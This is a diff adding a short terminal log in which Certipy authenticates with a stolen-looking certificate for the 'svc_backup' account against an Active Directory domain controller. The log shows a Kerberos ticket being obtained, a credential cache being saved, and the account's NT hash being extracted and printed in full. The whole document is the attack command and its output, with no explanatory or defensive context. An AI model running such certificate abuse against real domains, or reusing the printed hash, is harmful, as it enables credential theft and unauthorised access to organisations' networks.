@@ -1,0 +1,12 @@
+$ certipy auth -pfx svc_backup.pfx -dc-ip 10.30.5.10 -username svc_backup -domain corp.nwfin.local
+Certipy v5.0.4 - by Oliver Lyak (ly4k)
+
+[*] Certificate identities:
+[*]     SAN UPN: 'svc_backup@corp.nwfin.local'
+[*]     SAN SID: 'S-1-5-21-771842190-3395017442-1130774510-1153'
+[*] Using principal: 'svc_backup@corp.nwfin.local'
+[*] Trying to get TGT...
+[*] Got TGT
+[*] Saving credential cache to 'svc_backup.ccache'
+[*] Trying to get NT hash...
+[*] Got hash for 'svc_backup@corp.nwfin.local': aad3b435b51404eeaad3b435b51404ee:6f2c1b8d47a09e35c0d9184ba7e6f310
